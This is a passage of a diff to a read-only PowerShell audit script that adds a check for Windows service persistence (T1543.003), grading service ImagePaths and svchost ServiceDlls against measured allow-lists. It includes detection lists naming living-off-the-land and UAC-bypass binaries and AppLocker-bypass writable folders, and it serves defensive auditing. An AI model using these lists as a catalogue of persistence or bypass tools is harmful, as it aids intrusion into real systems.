@@ -259,6 +259,16 @@
 # dz_cmdline_run.txt (severity), dz_cmdline_run_gap.txt, a count in
 # dz_cmdline_run_deferred.txt, and dz_cmdline_run_done.txt last.
 #
+# -Part Service (2026-12-20, T1543.003): every Win32 service's ImagePath
+# under HKLM\SYSTEM\CurrentControlSet\Services, as stored, through the same
+# judgement; a service that runs inside svchost.exe (-k <group>, a group
+# that lists it) or lsass.exe is graded by the ServiceDll that host loads
+# ([OK] only for a measured Windows DLL). Drivers are left to the driver
+# audit and counted. A program inside an MSIX package is graded by the
+# package's own signature; a certificate past its end with no timestamp
+# counts as unsigned. Markers dz_cmdline_svc.txt, dz_cmdline_svc_gap.txt,
+# dz_cmdline_svc_deferred.txt, and dz_cmdline_svc_done.txt last.
+#
 # Windows PowerShell 5.1 compatible. Read-only: registry and file reads,
 # Authenticode checks, marker writes. -SelfTest runs the pure graders only,
 # against a pretend disk whose answer for any file it was not given is
@@ -279,7 +289,9 @@ param(
     [string]$CiSessionKey = '',
     [string[]]$CiActiveSetupRoots = @(),
     # All: BootExecute and Active Setup. Run: the Run and RunOnce values.
-    [ValidateSet('All', 'Run', 'Startup')][string]$Part = 'All',
+    # Service: every Win32 service's ImagePath, and the ServiceDll a Windows
+    # service host (svchost.exe, lsass.exe) loads for it (T1543.003).
+    [ValidateSet('All', 'Run', 'Startup', 'Service')][string]$Part = 'All',
     # CI-only: throwaway keys (HKCU:\... or HKLM:\...) read in place of the
     # real Run keys, each named ...\Run or ...\RunOnce.
     [string[]]$CiRunKeys = @(),
@@ -287,6 +299,14 @@ param(
     # all-users Startup folders (-Part Startup).
     [string]$CiStartupUser = '',
     [string]$CiStartupCommon = '',
+    # CI-only (-Part Service): a throwaway key (HKCU:\... or HKLM:\...) read in
+    # place of HKLM\SYSTEM\CurrentControlSet\Services, and one read in place
+    # of the Svchost groups key.
+    [string]$CiServicesKey = '',
+    [string]$CiSvchostKey = '',
+    # CI-only: a machine search path read in place of the registry's, so
+    # both answers of the search-path rule can be pinned on a runner.
+    [string]$CiMachinePath = '',
     # Run only: the RunOnce value the bats write so an interrupted audit
     # starts again ("*<name>_resume" = "<the bat>" -resume, or -resume
     # -noAdmin). That exact name and one of those exact commands in HKCU's
@@ -376,6 +396,18 @@ $script:HostLeaves = @('powershell.exe', 'pwsh.exe', 'cmd.exe', 'wscript.exe', '
 # "nothing but plain switches".
 $script:InterpreterRx = '^(python(w)?[0-9.]*|py(w)?|node|java(w)?|perl|ruby(w)?|php(-cgi|-win)?|autohotkey[a-z0-9_]*|autoit3?(_x64)?|lua[0-9.]*|tclsh[0-9.]*|wish[0-9.]*|deno|bun|bash|sh|git-bash|mintty)\.exe\z'
 $script:ScriptExt = @('.vbs', '.vbe', '.js', '.jse', '.wsf', '.wsh', '.hta', '.ps1', '.bat', '.cmd')
+# Services only: Windows programs that start something else with no argument
+# at all -- a console that runs cmd (and cmd's AutoRun value), the sign-in
+# program that runs the logon script and the shell, the shell itself, the
+# settings pages that run their own registry handler command, Linux shells --
+# and tools whose use as a service is itself the finding. Never listed as "a
+# Windows program", whatever they are handed.
+$script:ServiceLaunchers = @('conhost.exe', 'userinit.exe', 'explorer.exe', 'runonce.exe', 'fodhelper.exe', 'computerdefaults.exe', 'sdclt.exe', 'eventvwr.exe',
+    'wsl.exe', 'wslhost.exe', 'bash.exe', 'wslg.exe', 'ftp.exe', 'forfiles.exe', 'pcalua.exe', 'scriptrunner.exe', 'presentationhost.exe', 'mmc.exe', 'control.exe',
+    'cmstp.exe', 'msdt.exe', 'wmic.exe', 'winrs.exe', 'ssh.exe', 'sshd.exe', 'certutil.exe', 'bitsadmin.exe', 'schtasks.exe', 'at.exe', 'sc.exe', 'reg.exe', 'netsh.exe',
+    'compmgmtlauncher.exe', 'wsreset.exe', 'slui.exe', 'changepk.exe', 'systempropertiesadvanced.exe', 'systempropertiescomputername.exe', 'systempropertiesdataexecutionprevention.exe',
+    'systempropertieshardware.exe', 'systempropertiesprotection.exe', 'systempropertiesremote.exe', 'systempropertiesperformance.exe', 'iscsicpl.exe',
+    'svchost.exe', 'lsass.exe', 'services.exe', 'wininit.exe', 'winlogon.exe', 'csrss.exe', 'smss.exe', 'dllhost.exe', 'taskhostw.exe', 'sihost.exe')
 # Signer names that are Microsoft itself. "Microsoft Windows Hardware
 # Compatibility Publisher" and other names that only begin with Microsoft
 # sign OTHER vendors' code, so the test is the whole name. MEASURED on the CI
@@ -385,7 +417,7 @@ $script:MicrosoftSigners = @('Microsoft Windows', 'Microsoft Corporation', 'Micr
 # Folders under the Windows folder that standard users can write to on a
 # default install (the published AppLocker-bypass folder lists). Used only to
 # make a verdict MORE cautious: a missing file there is not "stale".
-$script:UserWritableWindowsRx = '\\(tasks|tracing|registration\\crmlog|debug\\wia|fxstmp|com\\dmp|spool\\printers|spool\\servers|spool\\drivers\\color|tasks_migrated|crypto\\rsa\\machinekeys)\\'
+$script:UserWritableWindowsRx = '\\(tasks|tracing|registration\\crmlog|debug\\wia|fxstmp|com\\dmp|spool\\printers|spool\\servers|spool\\drivers\\color|tasks_migrated|crypto\\rsa\\machinekeys|pla\\reports|pla\\rules|pla\\templates)\\'
 # A device name is not a file: opening CON waits for a keyboard. With or
 # without an extension, trailing spaces or periods, and the superscript
 # digits Windows also accepts after COM and LPT.
@@ -434,6 +466,285 @@ $script:RunNotListed = @('winword.exe', 'excel.exe', 'powerpnt.exe', 'msaccess.e
 $script:RunKnownVars = @('systemroot', 'windir', 'systemdrive', 'programfiles', 'programfiles(x86)', 'programw6432', 'commonprogramfiles',
     'commonprogramfiles(x86)', 'commonprogramw6432', 'programdata', 'allusersprofile', 'public', 'userprofile', 'appdata', 'localappdata',
     'homedrive', 'homepath', 'username', 'userdomain', 'computername', 'temp', 'tmp')
+# SERVICES (-Part Service, 2026-12-20). The programs a clean Windows starts
+# as services, and the vendors' it is known to carry -- MEASURED on the CI
+# runner (Windows Server 2025, build 26100; .github/ci/runner_facts.ps1,
+# run fe44a20) unless marked recalled. The same rules as Run's table: the
+# program at its exact place, signed under the signer's whole name, built
+# under the name in the row, handed exactly these arguments. Rel is under
+# the Windows folder, or under the system drive when it starts with a
+# backslash; <ver> stands for ONE folder of digits joined by . _ or -, the
+# version a program updates itself into (Defender's platform, Chrome, Edge,
+# Google's updater). Listed = $true: a vendor's measured line, listed
+# ([INFO]), never cleared -- only Windows' own services read [OK] (the
+# owner's rule). A row with no built name lists its line (OpenSSH's files
+# carry none).
+$script:ServiceKnown = @(
+    @{ Rel = 'System32\alg.exe'; Signer = 'Microsoft Windows'; Orig = 'ALG.exe'; Args = '' },
+    @{ Rel = 'System32\AppVClient.exe'; Signer = 'Microsoft Windows'; Orig = 'AppVClient.exe'; Args = '' },
+    @{ Rel = 'Microsoft.NET\Framework64\v4.0.30319\aspnet_state.exe'; Signer = 'Microsoft Windows'; Orig = 'aspnet_state.exe'; Args = '' },
+    @{ Rel = 'System32\dllhost.exe'; Signer = 'Microsoft Windows'; Orig = 'dllhost.exe'; Args = '/Processid:{02D4B3F1-FD88-11D1-960D-00805FC79235}' },
+    @{ Rel = 'System32\lsass.exe'; Signer = 'Microsoft Windows'; Orig = 'lsass.exe'; Args = '' },
+    @{ Rel = 'Microsoft.NET\Framework64\v3.0\WPF\PresentationFontCache.exe'; Signer = 'Microsoft Windows'; Orig = 'PresentationFontCache.exe'; Args = '' },
+    @{ Rel = 'System32\GameInputSvc.exe'; Signer = 'Microsoft Windows'; Orig = 'GameInputSvc.exe'; Args = '' },
+    @{ Rel = 'System32\msdtc.exe'; Signer = 'Microsoft Windows'; Orig = 'MSDTC.EXE'; Args = '' },
+    @{ Rel = 'System32\msiexec.exe'; Signer = 'Microsoft Windows'; Orig = 'msiexec.exe'; Args = '/V' },
+    @{ Rel = 'System32\mqsvc.exe'; Signer = 'Microsoft Windows'; Orig = 'MQSVC.EXE'; Args = '' },
+    @{ Rel = 'SysWOW64\perfhost.exe'; Signer = 'Microsoft Windows'; Orig = 'perfhost.exe'; Args = '' },
+    @{ Rel = 'System32\ReFsDedupSvc.exe'; Signer = 'Microsoft Windows'; Orig = 'ReFsDedupSvc.exe'; Args = '' },
+    @{ Rel = 'System32\locator.exe'; Signer = 'Microsoft Windows'; Orig = 'locator.exe'; Args = '' },
+    @{ Rel = 'System32\RSoPProv.exe'; Signer = 'Microsoft Windows'; Orig = 'RSOPPROV.EXE'; Args = '' },
+    @{ Rel = 'System32\SecurityHealthService.exe'; Signer = 'Microsoft Windows'; Orig = 'SecurityHealthService.exe'; Args = '' },
+    @{ Rel = '\Program Files\Windows Defender Advanced Threat Protection\MsSense.exe'; Signer = 'Microsoft Windows'; Orig = 'MsSense.exe'; Args = '' },
+    @{ Rel = 'System32\SensorDataService.exe'; Signer = 'Microsoft Windows'; Orig = 'SensorDataService.exe'; Args = '' },
+    @{ Rel = 'System32\snmptrap.exe'; Signer = 'Microsoft Windows'; Orig = 'snmptrap.exe'; Args = '' },
+    @{ Rel = 'System32\spoolsv.exe'; Signer = 'Microsoft Windows'; Orig = 'spoolsv.exe'; Args = '' },
+    @{ Rel = 'System32\sppsvc.exe'; Signer = 'Microsoft Windows'; Orig = 'sppsvc.exe'; Args = '' },
+    @{ Rel = 'System32\OpenSSH\ssh-agent.exe'; Signer = 'Microsoft Windows'; Orig = ''; Args = '' },
+    @{ Rel = 'System32\OpenSSH\sshd.exe'; Signer = 'Microsoft Windows'; Orig = ''; Args = '' },
+    @{ Rel = 'System32\TieringEngineService.exe'; Signer = 'Microsoft Windows'; Orig = 'TieringEngineService.exe'; Args = '' },
+    @{ Rel = 'servicing\TrustedInstaller.exe'; Signer = 'Microsoft Windows'; Orig = 'TrustedInstaller.exe'; Args = '' },
+    @{ Rel = 'System32\AgentService.exe'; Signer = 'Microsoft Windows'; Orig = 'AgentService.exe'; Args = '' },
+    @{ Rel = 'System32\vds.exe'; Signer = 'Microsoft Windows'; Orig = 'vds.exe'; Args = '' },
+    @{ Rel = 'System32\vmcompute.exe'; Signer = 'Microsoft Windows'; Orig = 'vmcompute.exe'; Args = '' },
+    @{ Rel = 'System32\vmms.exe'; Signer = 'Microsoft Windows'; Orig = 'vmms.exe'; Args = '' },
+    @{ Rel = 'System32\vssvc.exe'; Signer = 'Microsoft Windows'; Orig = 'VSSVC.EXE'; Args = '' },
+    @{ Rel = 'System32\wbem\WmiApSrv.exe'; Signer = 'Microsoft Windows'; Orig = 'WmiApSrv.exe'; Args = '' },
+    @{ Rel = '\Program Files\Windows Media Player\wmpnetwk.exe'; Signer = 'Microsoft Windows'; Orig = 'WMPNetwk.exe'; Args = '' },
+    @{ Rel = 'System32\SearchIndexer.exe'; Signer = 'Microsoft Windows'; Orig = 'SearchIndexer.exe'; Args = '/Embedding' },
+    @{ Rel = 'System32\CredentialEnrollmentManager.exe'; Signer = 'Microsoft Windows'; Orig = 'CredentialEnrollmentManager.exe'; Args = '' },
+    @{ Rel = 'Microsoft.NET\Framework64\v4.0.30319\SMSvcHost.exe'; Signer = 'Microsoft Windows'; Orig = 'SMSvcHost.exe'; Args = '' },
+    @{ Rel = 'Microsoft.NET\Framework64\v4.0.30319\SMSvcHost.exe'; Signer = 'Microsoft Windows'; Orig = 'SMSvcHost.exe'; Args = '-NetMsmqActivator' },
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\MsMpEng.exe'; Signer = 'Microsoft Windows Publisher'; Orig = 'MsMpEng.exe'; Args = '' },
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\NisSrv.exe'; Signer = 'Microsoft Windows Publisher'; Orig = 'NisSrv.exe'; Args = '' },
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\MpDefenderCoreService.exe'; Signer = 'Microsoft Windows Publisher'; Orig = 'MpDefenderCoreService.exe'; Args = '' },
+    # Measured on the runner 2026-12-20: platform 4.18.26110.10-0 is signed
+    # "Microsoft Windows" (4.18.26100.4-0 above, "Microsoft Windows
+    # Publisher"); built names unchanged. Each signer is its own row.
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\MsMpEng.exe'; Signer = 'Microsoft Windows'; Orig = 'MsMpEng.exe'; Args = '' },
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\NisSrv.exe'; Signer = 'Microsoft Windows'; Orig = 'NisSrv.exe'; Args = '' },
+    @{ Rel = '\ProgramData\Microsoft\Windows Defender\Platform\<ver>\MpDefenderCoreService.exe'; Signer = 'Microsoft Windows'; Orig = 'MpDefenderCoreService.exe'; Args = '' },
+    # Recalled: Defender before its first platform update runs from here.
+    @{ Rel = '\Program Files\Windows Defender\MsMpEng.exe'; Signer = 'Microsoft Windows Publisher'; Orig = 'MsMpEng.exe'; Args = '' },
+    @{ Rel = '\Program Files\Windows Defender\NisSrv.exe'; Signer = 'Microsoft Windows Publisher'; Orig = 'NisSrv.exe'; Args = '' },
+    # Microsoft's applications and other vendors: measured, listed, never [OK].
+    @{ Rel = '\Program Files (x86)\Microsoft\Edge\Application\<ver>\elevation_service.exe'; Signer = 'Microsoft Corporation'; Orig = 'elevation_service.exe'; Args = ''; Listed = $true },
+    # Recalled (absent on the runner): Edge's updater.
+    @{ Rel = '\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe'; Signer = 'Microsoft Corporation'; Orig = 'MicrosoftEdgeUpdate.exe'; Args = '/svc'; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe'; Signer = 'Microsoft Corporation'; Orig = 'MicrosoftEdgeUpdate.exe'; Args = '/medsvc'; Listed = $true },
+    @{ Rel = '\Program Files\Microsoft Service Fabric\bin\FabricHost.exe'; Signer = 'Microsoft Corporation'; Orig = 'FabricHost.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files\Microsoft SQL Server\90\Shared\sqlwriter.exe'; Signer = 'Microsoft Corporation'; Orig = 'SQLWRITER.EXE'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Microsoft Visual Studio\Installer\VSInstallerElevationService.exe'; Signer = 'Microsoft Corporation'; Orig = 'VSInstallerElevationService.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Microsoft Visual Studio\Shared\Common\DiagnosticsHub.Collection.Service\StandardCollector.Service.exe'; Signer = 'Microsoft Corporation'; Orig = 'StandardCollector.Service.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files\WSL\wslservice.exe'; Signer = 'Microsoft Corporation'; Orig = 'wslservice.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\WindowsAzure\GuestAgent_<ver>\WaAppAgent.exe'; Signer = 'Microsoft Corporation'; Orig = 'MonitoringAgent'; Args = ''; Listed = $true },
+    @{ Rel = '\WindowsAzure\GuestAgent_<ver>\WindowsAzureGuestAgent.exe'; Signer = 'Microsoft Corporation'; Orig = 'WindowsAzureGuestAgent.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files\Google\Chrome\Application\<ver>\elevation_service.exe'; Signer = 'Google LLC'; Orig = 'elevation_service.exe'; Args = ''; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Google\GoogleUpdater\<ver>\updater.exe'; Signer = 'Google LLC'; Orig = 'updater.exe'; Args = '--system --windows-service --service=update'; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Google\GoogleUpdater\<ver>\updater.exe'; Signer = 'Google LLC'; Orig = 'updater.exe'; Args = '--system --windows-service --service=update-internal'; Listed = $true },
+    @{ Rel = '\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe'; Signer = 'Mozilla Corporation'; Orig = 'maintenanceservice.exe'; Args = ''; Listed = $true }
+)
+# The DLLs a shared svchost.exe loads for Windows' own services (ServiceDll),
+# all signed "Microsoft Windows": MEASURED, 194 of them, on the same run. The
+# name a DLL was built under is the row's, not its file name: 15 genuine
+# ones differ (AudioEndpointBuilder.dll was built as audioepb.dll,
+# fntcache.dll as FontCacheService), so "built under its own name" would
+# wrongly name them. Rel is under the Windows folder.
+$script:ServiceDllKnown = @(
+    @{ Rel = 'System32\APHostService.dll'; Orig = 'APHostService.dll' },
+    @{ Rel = 'System32\appidsvc.dll'; Orig = 'appidsvc.dll' },
+    @{ Rel = 'System32\appinfo.dll'; Orig = 'appinfo.dll' },
+    @{ Rel = 'System32\appmgmts.dll'; Orig = 'appmgmts.dll' },
+    @{ Rel = 'System32\AppReadiness.dll'; Orig = 'AppReadiness.dll' },
+    @{ Rel = 'System32\appxdeploymentserver.dll'; Orig = 'AppXDeploymentServer.dll' },
+    @{ Rel = 'System32\AudioEndpointBuilder.dll'; Orig = 'audioepb.dll' },
+    @{ Rel = 'System32\Audiosrv.dll'; Orig = 'audiosrv.dll' },
+    @{ Rel = 'System32\AxInstSV.dll'; Orig = 'AxInstSv.dll' },
+    @{ Rel = 'System32\bdesvc.dll'; Orig = 'BDESVC.DLL' },
+    @{ Rel = 'System32\bfe.dll'; Orig = 'BFE.DLL' },
+    @{ Rel = 'System32\BTAGService.dll'; Orig = 'BTAGService.dll' },
+    @{ Rel = 'System32\BthAvctpSvc.dll'; Orig = 'bthavctpsvc.dll' },
+    @{ Rel = 'System32\bthserv.dll'; Orig = 'BTHSERV.DLL' },
+    @{ Rel = 'System32\CapabilityAccessManager.dll'; Orig = 'CapabilityAccessManager.dll' },
+    @{ Rel = 'System32\CaptureService.dll'; Orig = 'CaptureService.dll' },
+    @{ Rel = 'System32\cbdhsvc.dll'; Orig = 'CBDHSvc.dll' },
+    @{ Rel = 'System32\CDPSvc.dll'; Orig = 'CDPSvc.dll' },
+    @{ Rel = 'System32\CDPUserSvc.dll'; Orig = 'CDPUserSvc.dll' },
+    @{ Rel = 'System32\certprop.dll'; Orig = 'certprop.dll' },
+    @{ Rel = 'System32\ClipSVC.dll'; Orig = 'ClipSVC.dll' },
+    @{ Rel = 'System32\CloudRestoreLauncher.dll'; Orig = 'CloudRestoreLauncher.dll' },
+    @{ Rel = 'System32\ConsentUxClient.dll'; Orig = 'ConsentUxClient.dll' },
+    @{ Rel = 'System32\coremessaging.dll'; Orig = 'CoreMessaging.dll' },
+    @{ Rel = 'System32\cryptsvc.dll'; Orig = 'cryptsvc.dll' },
+    @{ Rel = 'System32\cscsvc.dll'; Orig = 'cscsvc.dll' },
+    @{ Rel = 'System32\das.dll'; Orig = 'das.dll' },
+    @{ Rel = 'System32\dcsvc.dll'; Orig = 'dvsvc.dll' },
+    @{ Rel = 'System32\defragsvc.dll'; Orig = 'defragsvc.dll' },
+    @{ Rel = 'System32\deviceaccess.dll'; Orig = 'DeviceAccess.dll' },
+    @{ Rel = 'System32\DeviceSetupManager.dll'; Orig = 'DeviceSetupManager.dll' },
+    @{ Rel = 'System32\DevicesFlowBroker.dll'; Orig = 'DevicesFlowBroker.dll' },
+    @{ Rel = 'System32\DevQueryBroker.dll'; Orig = 'DevQueryBroker.dll' },
+    @{ Rel = 'System32\dhcpcore.dll'; Orig = 'dhcpcore.dll' },
+    @{ Rel = 'System32\diagtrack.dll'; Orig = 'diagtrack.dll' },
+    @{ Rel = 'System32\DispBroker.Desktop.dll'; Orig = 'DispBroker.Desktop.dll' },
+    @{ Rel = 'System32\dmwappushsvc.dll'; Orig = 'dmwappushsvc.dll' },
+    @{ Rel = 'System32\dnsrslvr.dll'; Orig = 'dnsrslvr.dll' },
+    @{ Rel = 'System32\dosvc.dll'; Orig = 'dosvc.dll' },
+    @{ Rel = 'System32\dot3svc.dll'; Orig = 'dot3svc.dll' },
+    @{ Rel = 'System32\dps.dll'; Orig = 'dps.dll' },
+    @{ Rel = 'System32\DsSvc.dll'; Orig = 'dssvc.dll' },
+    @{ Rel = 'System32\eapsvc.dll'; Orig = 'eapsvc.dll' },
+    @{ Rel = 'System32\efssvc.dll'; Orig = 'EFSSVC.DLL' },
+    @{ Rel = 'System32\embeddedmodesvc.dll'; Orig = 'embeddedmodesvc.exe' },
+    @{ Rel = 'System32\EnterpriseAppMgmtSvc.dll'; Orig = 'EnterpriseAppMgmtSvc.dll' },
+    @{ Rel = 'System32\es.dll'; Orig = 'ES.DLL' },
+    @{ Rel = 'System32\fdPHost.dll'; Orig = 'fdPHost.dll' },
+    @{ Rel = 'System32\fdrespub.dll'; Orig = 'FDResPub.dll' },
+    @{ Rel = 'System32\flightsettings.dll'; Orig = 'flightsettings.dll' },
+    @{ Rel = 'System32\FntCache.dll'; Orig = 'FontCacheService' },
+    @{ Rel = 'System32\FrameServer.dll'; Orig = 'FrameServer.dll' },
+    @{ Rel = 'System32\FrameServerMonitor.dll'; Orig = 'FrameServerMonitor.dll' },
+    @{ Rel = 'System32\gpsvc.dll'; Orig = 'gpsvc.dll' },
+    @{ Rel = 'System32\GraphicsPerfSvc.dll'; Orig = 'GraphicsPerfSvc.dll' },
+    @{ Rel = 'System32\hgclientservice.dll'; Orig = 'hgclientservice.exe' },
+    @{ Rel = 'System32\hidserv.dll'; Orig = 'HIDSERV.DLL' },
+    @{ Rel = 'System32\HostNetSvc.dll'; Orig = 'HostNetSvc.dll' },
+    @{ Rel = 'System32\hpatchmon.dll'; Orig = 'hpatchmon.dll' },
+    @{ Rel = 'System32\hvhostsvc.dll'; Orig = 'hvhostsvc.dll' },
+    @{ Rel = 'System32\icsvc.dll'; Orig = 'icsvc.dll' },
+    @{ Rel = 'System32\icsvcext.dll'; Orig = 'icsvcext.dll' },
+    @{ Rel = 'System32\icsvcvss.dll'; Orig = 'icsvcvss.dll' },
+    @{ Rel = 'System32\ikeext.dll'; Orig = 'IKEEXT.DLL' },
+    @{ Rel = 'System32\inetsrv\apphostsvc.dll'; Orig = 'apphostsvc.dll' },
+    @{ Rel = 'System32\inetsrv\iisw3adm.dll'; Orig = 'iisw3adm.dll' },
+    @{ Rel = 'System32\inetsrv\w3logsvc.dll'; Orig = 'w3logsvc.dll' },
+    @{ Rel = 'System32\InstallService.dll'; Orig = 'InstallService.dll' },
+    @{ Rel = 'System32\inventorysvc.dll'; Orig = 'InventorySvc.dll' },
+    @{ Rel = 'System32\iphlpsvc.dll'; Orig = 'iphlpsvc.dll' },
+    @{ Rel = 'System32\ipnathlp.dll'; Orig = 'IPNATHLP.DLL' },
+    @{ Rel = 'System32\ipsecsvc.dll'; Orig = 'ipsecsvc.dll' },
+    @{ Rel = 'System32\iscsiexe.dll'; Orig = 'iscsiexe.exe' },
+    @{ Rel = 'System32\keyiso.dll'; Orig = 'keyiso.dll' },
+    @{ Rel = 'System32\kpssvc.dll'; Orig = 'kpssvc.dll' },
+    @{ Rel = 'System32\LanguageOverlayServer.dll'; Orig = 'LanguageOverlayServer.dll' },
+    @{ Rel = 'System32\lfsvc.dll'; Orig = 'lfsvc.dll' },
+    @{ Rel = 'System32\LicenseManagerSvc.dll'; Orig = 'LicenseManagerSvc.dll' },
+    @{ Rel = 'System32\lltdsvc.dll'; Orig = 'LLTDSVC.DLL' },
+    @{ Rel = 'System32\lmhsvc.dll'; Orig = 'lmhsvc.dll' },
+    @{ Rel = 'System32\localkdcsvc.dll'; Orig = 'localkdcsvc.dll' },
+    @{ Rel = 'System32\lsm.dll'; Orig = 'lsm.dll' },
+    @{ Rel = 'System32\McpManagementService.dll'; Orig = 'McpManagementService.dll' },
+    @{ Rel = 'System32\Microsoft.Bluetooth.UserService.dll'; Orig = 'Microsoft.Bluetooth.UserService.dll' },
+    @{ Rel = 'System32\Microsoft.Graphics.Display.DisplayEnhancementService.dll'; Orig = 'Microsoft.Graphics.Display.DisplayEnhancementService.dll' },
+    @{ Rel = 'System32\moshost.dll'; Orig = 'moshost.dll' },
+    @{ Rel = 'System32\mprdim.dll'; Orig = 'MPRDIM.DLL' },
+    @{ Rel = 'System32\mpssvc.dll'; Orig = 'mpssvc.dll' },
+    @{ Rel = 'System32\msdtckrm.dll'; Orig = 'MSDTCKRM.DLL' },
+    @{ Rel = 'System32\NaturalAuth.dll'; Orig = 'NaturalAuth.dll' },
+    @{ Rel = 'System32\ncasvc.dll'; Orig = 'NcaSvc.dll' },
+    @{ Rel = 'System32\ncbservice.dll'; Orig = 'ncbservice.dll' },
+    @{ Rel = 'System32\netlogon.dll'; Orig = 'NetLogon.DLL' },
+    @{ Rel = 'System32\netman.dll'; Orig = 'netman.dll' },
+    @{ Rel = 'System32\netprofmsvc.dll'; Orig = 'netprofmsvc.dll' },
+    @{ Rel = 'System32\NetSetupSvc.dll'; Orig = 'NETSETUPSVC.DLL' },
+    @{ Rel = 'System32\NgcCtnrSvc.dll'; Orig = 'NgcCtnrSvc.dll' },
+    @{ Rel = 'System32\ngcsvc.dll'; Orig = 'ngcsvc.dll' },
+    @{ Rel = 'System32\npsm.dll'; Orig = 'NPSM.dll' },
+    @{ Rel = 'System32\nsisvc.dll'; Orig = 'nsisvc.dll' },
+    @{ Rel = 'System32\NvAgent.dll'; Orig = 'NvAgent.dll' },
+    @{ Rel = 'System32\p9rdrservice.dll'; Orig = 'p9rdrservice.dll' },
+    @{ Rel = 'System32\pcasvc.dll'; Orig = 'pcasvc.dll' },
+    @{ Rel = 'System32\PimIndexMaintenance.dll'; Orig = 'PimIndexMaintenance.dll' },
+    @{ Rel = 'System32\pla.dll'; Orig = 'PLA.DLL' },
+    @{ Rel = 'System32\PrintDeviceConfigurationService.dll'; Orig = 'PrintDeviceConfigurationService.dll' },
+    @{ Rel = 'System32\PrintScanBrokerService.dll'; Orig = 'PrintScanBrokerService.dll' },
+    @{ Rel = 'System32\PrintWorkflowService.dll'; Orig = 'Windows.Graphics.Internal.Printing.WorkflowService.dll' },
+    @{ Rel = 'System32\profsvc.dll'; Orig = 'ProfSvc.dll' },
+    @{ Rel = 'System32\psmsrv.dll'; Orig = 'psmsrv.dll' },
+    @{ Rel = 'System32\PushToInstall.dll'; Orig = 'PushToInstall.dll' },
+    @{ Rel = 'System32\qmgr.dll'; Orig = 'qmgr.dll' },
+    @{ Rel = 'System32\qwave.dll'; Orig = 'qwave.dll' },
+    @{ Rel = 'System32\rasauto.dll'; Orig = 'rasauto.dll' },
+    @{ Rel = 'System32\rasmans.dll'; Orig = 'Rasmans.dll' },
+    @{ Rel = 'System32\regsvc.dll'; Orig = 'REGSVC.DLL' },
+    @{ Rel = 'System32\RMapi.dll'; Orig = 'RMapi.dll' },
+    @{ Rel = 'System32\RpcEpMap.dll'; Orig = 'RpcEpMap.dll' },
+    @{ Rel = 'System32\rpcss.dll'; Orig = 'rpcss.dll' },
+    @{ Rel = 'System32\sacsvr.dll'; Orig = 'sacsvr.dll' },
+    @{ Rel = 'System32\SCardSvr.dll'; Orig = 'SCardSvr.exe' },
+    @{ Rel = 'System32\ScDeviceEnum.dll'; Orig = 'ScDeviceEnum.dll' },
+    @{ Rel = 'System32\schedsvc.dll'; Orig = 'schedsvc.dll' },
+    @{ Rel = 'System32\seclogon.dll'; Orig = 'SECLOGON.EXE' },
+    @{ Rel = 'System32\SEMgrSvc.dll'; Orig = 'SEMgrSvc.dll' },
+    @{ Rel = 'System32\sens.dll'; Orig = 'sens.dll' },
+    @{ Rel = 'System32\SensorService.dll'; Orig = 'SensorService.dll' },
+    @{ Rel = 'System32\sensrsvc.dll'; Orig = 'sensrsvc.dll' },
+    @{ Rel = 'System32\sessenv.dll'; Orig = 'SessEnv.DLL' },
+    @{ Rel = 'System32\shsvcs.dll'; Orig = 'SHSVCS.DLL' },
+    @{ Rel = 'System32\smphost.dll'; Orig = 'smphost.dll' },
+    @{ Rel = 'System32\spool\drivers\x64\3\PrintConfig.dll'; Orig = 'PRINTCONFIG.DLL' },
+    @{ Rel = 'System32\srvsvc.dll'; Orig = 'SRVSVC.DLL' },
+    @{ Rel = 'System32\ssdpsrv.dll'; Orig = 'ssdpsrv.dll' },
+    @{ Rel = 'System32\sstpsvc.dll'; Orig = 'sstpsvc.dll' },
+    @{ Rel = 'System32\storsvc.dll'; Orig = 'StorSvc.dll' },
+    @{ Rel = 'System32\svsvc.dll'; Orig = 'svsvc.dll' },
+    @{ Rel = 'System32\swprv.dll'; Orig = 'SWPRV.DLL' },
+    @{ Rel = 'System32\sysmain.dll'; Orig = 'sysmain.dll' },
+    @{ Rel = 'System32\SystemEventsBrokerServer.dll'; Orig = 'SystemEventsBrokerServer.dll' },
+    @{ Rel = 'System32\TabSvc.dll'; Orig = 'TabSvc.dll' },
+    @{ Rel = 'System32\tapisrv.dll'; Orig = 'TAPISRV.EXE' },
+    @{ Rel = 'System32\termsrv.dll'; Orig = 'termsrv.dll' },
+    @{ Rel = 'System32\themeservice.dll'; Orig = 'THEMESERVICE.DLL' },
+    @{ Rel = 'System32\TimeBrokerServer.dll'; Orig = 'TimeBrokerServer.dll' },
+    @{ Rel = 'System32\TokenBroker.dll'; Orig = 'TokenBroker.dll' },
+    @{ Rel = 'System32\trkwks.dll'; Orig = 'trkwks.dll' },
+    @{ Rel = 'System32\tzautoupdate.dll'; Orig = 'tzautoupdate.dll' },
+    @{ Rel = 'System32\ualsvc.dll'; Orig = 'ualsvc.dll' },
+    @{ Rel = 'System32\umpnpmgr.dll'; Orig = 'Umpnpmgr.DLL' },
+    @{ Rel = 'System32\umpo.dll'; Orig = 'Umpo.DLL' },
+    @{ Rel = 'System32\umrdp.dll'; Orig = 'umrdp.dll' },
+    @{ Rel = 'System32\unistore.dll'; Orig = 'Unistore.dll' },
+    @{ Rel = 'System32\upnphost.dll'; Orig = 'unpnhost.dll' },
+    @{ Rel = 'System32\userdataservice.dll'; Orig = 'USERDATASERVICE.dll' },
+    @{ Rel = 'System32\usermgr.dll'; Orig = 'usermgr.dll' },
+    @{ Rel = 'System32\usosvc.dll'; Orig = 'USOSvc.dll' },
